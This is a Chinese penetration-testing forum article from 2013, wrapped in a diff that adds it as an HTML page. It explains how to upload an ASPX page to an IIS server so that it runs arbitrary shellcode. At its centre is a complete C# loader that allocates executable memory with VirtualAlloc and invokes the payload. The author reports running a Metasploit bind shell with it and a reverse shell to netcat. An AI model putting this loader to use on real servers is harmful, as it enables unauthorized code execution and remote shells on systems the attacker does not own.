@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>利用ASPX执行shellcode</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>利用ASPX执行shellcode</h1>
+
+<div class="meta">
+
+作者：intosec
+
+<br>
+
+发布时间：2013-05-03 22:20:46
+
+<br>
+
+浏览：12426
+
+&nbsp;&nbsp;
+
+评论：58
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">利用ASPX执行shellcode</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-03 22:20:46</span>
+<span class="meta_comments"><a href="articles-22683.html#comments">58</a></span>
+                        <span class="meta_author"><a href="members-profile-5892.html" title="intosec" rel="author" class="article-meta-data"><i class="fa fa-user"></i>intosec</a></span>
+                        <span class="meta_eyes">12426</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">（原帖在90sec上，当时准备先发到t00ls的，但是那几天t00ls一直大姨妈，就拿去90sec申请账号用了。和原帖相比内容稍有改动。）<br>
+<br>
+&nbsp; &nbsp; 首先说明一下，这种方法有一定的局限性，并且只有在一些比较特殊的情况下才需要使用，比如exe文件传不上去、传上去不执行等等。使用这种方法的环境要求：服务器支持aspx，并且你能够向服务器上传aspx文件并访问。<br>
+<br>
+1.基本原理<br>
+&nbsp; &nbsp; 先给服务器上传个aspx文件，内容如下：<div id="code0"><pre><code class="csharp">&lt;%@ Page Language="C#" AutoEventWireup="true"&nbsp; &nbsp;Inherits="System.Web.UI.Page" %&gt;<br>
+&lt;%@ Import Namespace="System" %&gt;<br>
+<br>
+&lt;script runat="server"&gt;<br>
+&nbsp; &nbsp; protected void Page_Load(object sender, EventArgs e)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Response.Write(Hello());<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; private string Hello()<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return "Hello World";<br>
+&nbsp; &nbsp; }<br>
+&lt;/script&gt;</code></pre></div>用.NET做过网站的同学应该比我清楚这些代码的执行原理，简单说就是我在这个页面的前端部分放入了后台代码，在你访问页面时，会触发Page_Load事件，并调用Hello()这个成员函数，后台代码可以是C#或者VB。在开发.NET网站的时候，网站源码大都是以xxx.aspx和xxx.aspx.cs（或者xxx.aspx.vb）这种形式组织的，.cs文件或.vb文件就是对应的后台代码。通常网站发布后，这些后台代码都被编译成dll文件，所以你是修改不了的，但是前端依然可以插入后台代码，如果前端和后台都定义了Page_Load事件，微软也有一个默认的规则来控制两者的执行顺序：前端先于后台执行，所以你不用担心写上去的代码不会被执行。<br>
+&nbsp; &nbsp; 除此之外，直接将xxx.aspx和xxx.aspx.cs这种代码放到网站目录下，它也是可以正常执行的，我相信你有时候也碰到过这种情况，这时你就可以直接将代码放到cs文件里了，效果是一样的。<br>
+上面页面执行结果就是：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305032205ab990b9036ffe3cd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305032205ab990b9036ffe3cd.png" class="size-full visible animated" width="369px"></a></div><br>
+&nbsp; &nbsp; 既然可以在前端写上后台代码并执行，而后台代码又支持.NET的大部分语法，那么也就可以利用这一点来执行任何你想要的，可以用.NET实现的并且权限允许的功能，用C#或VB来写都是可以的。<br>
+<br>
+2.利用方式<br>
+&nbsp; &nbsp; 利用这一点你可以完成很多工作，比如执行一条命令，启动一个程序，这就是为什么你会感觉aspx的webshell权限比asp高。因此利用它来执行shellcode也就不是什么难事。<div id="code1"><pre><code class="csharp">&lt;%@ Page Language="C#" AutoEventWireup="true" Inherits="System.Web.UI.Page" %&gt;<br>
+&lt;%@ Import Namespace="System" %&gt;<br>
+&lt;%@ Import Namespace="System.Runtime.InteropServices" %&gt;<br>
+<br>
+&lt;script runat="server"&gt;<br>
+&nbsp; &nbsp; delegate int MsfpayloadProc();<br>
+&nbsp; &nbsp; protected void Page_Load(object sender, EventArgs e)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;byte[] codeBytes = { /*你的shellcode*/<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; };<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;IntPtr handle = IntPtr.Zero;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;handle = VirtualAlloc(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;IntPtr.Zero,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;codeBytes.Length,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;MEM_COMMIT | MEM_RESERVE,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;PAGE_EXECUTE_READWRITE);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;try<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Marshal.Copy(codeBytes, 0, handle, codeBytes.Length);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;MsfpayloadProc msfpayload<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;= Marshal.GetDelegateForFunctionPointer(handle, typeof(MsfpayloadProc)) as MsfpayloadProc;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;msfpayload();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;finally<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;VirtualFree(handle, 0, MEM_RELEASE);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; //Windows API <br>
+&nbsp; &nbsp; [DllImport("Kernel32.dll", EntryPoint = "VirtualAlloc")]<br>
+&nbsp; &nbsp; public static extern IntPtr VirtualAlloc(IntPtr address, int size, uint allocType, uint protect);<br>
+&nbsp; &nbsp; [DllImport("Kernel32.dll", EntryPoint = "VirtualFree")]<br>
+&nbsp; &nbsp; public static extern bool VirtualFree(IntPtr address, int size, uint freeType);<br>
+&nbsp; &nbsp; //flags <br>
+&nbsp; &nbsp; const uint MEM_COMMIT = 0x1000;<br>
+&nbsp; &nbsp; const uint MEM_RESERVE = 0x2000;<br>
+&nbsp; &nbsp; const uint PAGE_EXECUTE_READWRITE = 0x40;<br>
+&nbsp; &nbsp; const uint MEM_RELEASE = 0x8000;<br>
+&lt;/script&gt;</code></pre></div>上传写好的aspx文件，然后访问，页面会一直显示为加载状态。我在测试页面里添加的shellcode是一个bind_tcp的msfpayload，监听的是65314端口（随手按的，如有雷同纯属巧合）。看一下端口开了没有：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050322055acef9b3bb7917ed.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050322055acef9b3bb7917ed.png" class="size-full visible animated" width="475px"></a></div><br>
+&nbsp; &nbsp; 再看一下进程：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050322057fdb13eb7848c0b7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050322057fdb13eb7848c0b7.png" class="size-full visible animated" width="471px"></a></div><br>
+&nbsp; &nbsp; 测试一下能不能上线：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305032206dc4b9f20a6eae018.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305032206dc4b9f20a6eae018.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp; 可以看到已经连上了，不过权限依然是Network Service。这时候，就算你把shellcode.aspx页面关闭了，msfpayload依然在运行，连接还是不会中断的。当然，重启网站的应用程序池，msfpayload就停止运行了。<br>
+<br>
+3.小结<br>
+&nbsp; &nbsp; 如果你可以提权，并直接上传和运行exe文件，你可以无视上面的废话，直接跳过本帖。此外，利用这种方法运行的shellcode，权限跟IIS进程的权限一致。如果shellcode执行了越权的操作，比如添加管理员，访问页面时连接会被重置，所以，别指望用它来提权，要是可以别人也早就想到了。<br>
+&nbsp; &nbsp; 那这么鸡肋的方法到底有什么用呢？你可以自己去发挥，shellcode嘛，我也不是很懂。<br>
+&nbsp; &nbsp; 我测试用的是win2k3+iis6，欢迎大家在其他环境下测试并反馈意见，包括安装了WAF的环境。<br>
+<br>
+后来找了个反弹shell到nc的shellcode试了一下，也成功了。shellcode是这种格式的：0xfc,0xe8,0x89,0x00。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/58/92_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5892.html"><span>intosec</span></a><span class="posts">27篇文章</span><span class="posts">419篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
